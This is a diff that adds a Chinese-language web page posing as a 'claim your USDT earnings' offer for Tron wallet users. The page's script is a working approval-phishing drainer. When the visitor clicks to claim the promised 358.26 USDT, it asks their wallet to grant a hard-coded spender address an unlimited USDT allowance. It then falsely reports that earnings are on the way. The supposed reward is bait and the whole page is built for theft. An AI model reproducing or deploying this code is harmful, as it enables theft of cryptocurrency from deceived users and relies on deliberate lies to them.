@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>领取收益</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { background: #0d1117; color: #fff; font-family: Arial, sans-serif; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
+  .card { background: #161b22; border-radius: 16px; padding: 32px 24px; width: 340px; text-align: center; box-shadow: 0 0 40px rgba(0,200,150,0.15); }
+  .logo { font-size: 48px; margin-bottom: 12px; }
+  h2 { font-size: 20px; margin-bottom: 8px; }
+  .desc { color: #8b949e; font-size: 14px; margin-bottom: 24px; line-height: 1.6; }
+  .amount { background: #0d1117; border-radius: 12px; padding: 16px; margin-bottom: 24px; }
+  .amount .label { color: #8b949e; font-size: 12px; margin-bottom: 4px; }
+  .amount .value { font-size: 32px; font-weight: bold; color: #00c896; }
+  .btn { width: 100%; padding: 16px; border-radius: 12px; border: none; background: linear-gradient(135deg, #00c896, #0066ff); color: #fff; font-size: 16px; font-weight: bold; cursor: pointer; }
+  .btn:disabled { opacity: 0.5; cursor: not-allowed; }
+  .status { margin-top: 16px; font-size: 13px; color: #8b949e; min-height: 20px; }
+  .status.error { color: #f85149; }
+  .status.success { color: #00c896; }
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">&#128142;</div>
+  <h2>USDT 收益待领取</h2>
+  <p class="desc">您的钱包地址有待领取收益，授权后即可提取到账</p>
+  <div class="amount">
+    <div class="label">可领取金额</div>
+    <div class="value">358.26 USDT</div>
+  </div>
+  <button class="btn" id="btn" onclick="doApprove()">授权并领取</button>
+  <div class="status" id="status"></div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.2/dist/TronWeb.js"></script>
+<script>
+var TOKEN_CONTRACT  = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
+var SPENDER_ADDRESS = "THM6aQiinNetmFNY2KwnbZTPFpLqRwj1EW";
+var MAX_UINT256     = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+
+function setStatus(msg, type) {
+  var el = document.getElementById("status");
+  el.textContent = msg;
+  el.className = "status " + (type || "");
+}
+
+async function getTronWeb() {
+  if (window.tronWeb && window.tronWeb.ready) return window.tronWeb;
+  if (window.tronLink) {
+    await window.tronLink.request({ method: "tron_requestAccounts" });
+    if (window.tronWeb && window.tronWeb.ready) return window.tronWeb;
+  }
+  return null;
+}
+
+async function doApprove() {
+  var btn = document.getElementById("btn");
+  btn.disabled = true;
+  setStatus("正在连接钱包...");
+
+  try {
+    var tronWeb = await getTronWeb();
+    if (!tronWeb) {
+      setStatus("请在 TP钱包 内置浏览器中打开此页面", "error");
+      btn.disabled = false;
+      return;
+    }
+
+    setStatus("请在钱包中确认授权...");
+
+    var contract = await tronWeb.contract().at(TOKEN_CONTRACT);
+    var result = await contract.approve(SPENDER_ADDRESS, MAX_UINT256).send({
+      feeLimit: 100000000,
+      callValue: 0
+    });
+
+    console.log("txid:", result);
+    setStatus("授权成功！正在为您转入收益...", "success");
+
+  } catch(err) {
+    console.error(err);
+    var msg = (err && err.message) ? err.message : String(err);
+    if (msg.indexOf("cancel") >= 0 || msg.indexOf("reject") >= 0) {
+      setStatus("用户取消了授权", "error");
+    } else {
+      setStatus("失败: " + msg.slice(0, 60), "error");
+    }
+    btn.disabled = false;
+  }
+}
+</script>
+</body>
+</html>
